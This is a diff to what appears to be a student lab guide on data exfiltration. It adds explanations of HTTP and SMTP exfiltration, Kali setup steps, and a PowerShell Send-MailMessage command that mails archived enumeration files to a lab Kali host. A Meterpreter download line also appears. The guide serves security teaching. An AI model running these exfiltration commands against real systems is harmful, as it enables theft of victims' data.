@@ -92,6 +92,10 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
    * download C:\temp\archives\exfil.zip /tmp
 
 ## 🌹HTTP🌹
+### ⚡How do attackers use HTTP data exfiltration?⚡
+* Attackers use HTTP data exfiltration to steal sensitive information from a compromised network by hiding stolen data inside standard, everyday web traffic.
+
+
 ### ⚡Kali⚡
 
 * `sudo apt update && sudo apt install pipx -y`
@@ -115,8 +119,31 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
 
 
 ### ⚡Kali⚡
+* Make sure that the files are readable: 
 
 <img width="597" height="141" alt="image" src="https://github.com/user-attachments/assets/76aa63ad-d268-4a30-81e3-0d82de8439b3" />
+
+***
+
+<img width="729" height="490" alt="image" src="https://github.com/user-attachments/assets/7fbae756-c837-4b8c-92e8-0910739e7b9e" />
+
+## 🌹SMTP🌹 
+### ⚡How do attackers use SMTP data exfiltration?⚡
+* Attackers use Simple Mail Transfer Protocol AKA SMTP data exfiltration by packaging stolen files, keystrokes, or credentials into outgoing emails and sending them to an external, attacker-controlled inbox.
+
+### ⚡Kali⚡ 
+1. Install the SMTP server onto your system: 
+   * `sudo apt install python3-aiosmtpd -y`
+
+2. Paste the receiver script:
+   * [Script](url)
+
+3. Run the receiver script: 
+   * `python3 /home/champuser/Desktop/smtp_receiver.py`
+
+### ⚡Windows⚡ 
+4. Send the attatchments as a ps1 file using PowerShell Send-MailMessage software: 
+   * `Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_out_pscompress.zip","C:\temp\archives\enum_out.cab" -SmtpServer 10.0.17.49 -Port 25`
 
 
 
